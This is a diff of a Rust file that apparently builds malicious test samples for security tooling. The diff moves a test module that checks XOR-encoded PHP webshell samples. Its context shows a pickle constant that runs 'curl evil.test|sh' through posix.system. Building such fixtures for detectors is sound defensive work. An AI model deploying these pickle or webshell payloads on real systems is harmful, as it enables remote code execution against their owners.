@@ -34,20 +34,6 @@ pub fn php_webshell(sample: PhpSample) -> Vec<u8> {
     encoded.iter().map(|b| b ^ key).collect()
 }
 
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    #[test]
-    fn samples_decode_to_php_and_are_not_stored_in_plaintext() {
-        for s in [PhpSample::SystemGet, PhpSample::SystemPost, PhpSample::EvalB64PostX, PhpSample::EvalB64PostP] {
-            let bytes = php_webshell(s);
-            assert!(bytes.starts_with(b"<?"));
-            assert!(bytes.ends_with(b"?>"));
-        }
-    }
-}
-
 /// Pickle that calls `posix.system` (protocol 2): the minimal malicious model payload.
 pub const EVIL_PICKLE: &[u8] = b"\x80\x02cposix\nsystem\nq\x00X\x11\x00\x00\x00curl evil.test|sh\x85R.";
 
@@ -81,4 +67,18 @@ pub fn stored_zip(entries: &[(&str, &[u8])]) -> Vec<u8> {
     out.extend_from_slice(&cd_off.to_le_bytes());
     out.extend_from_slice(&0u16.to_le_bytes());
     out
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn samples_decode_to_php_and_are_not_stored_in_plaintext() {
+        for s in [PhpSample::SystemGet, PhpSample::SystemPost, PhpSample::EvalB64PostX, PhpSample::EvalB64PostP] {
+            let bytes = php_webshell(s);
+            assert!(bytes.starts_with(b"<?"));
+            assert!(bytes.ends_with(b"?>"));
+        }
+    }
 }
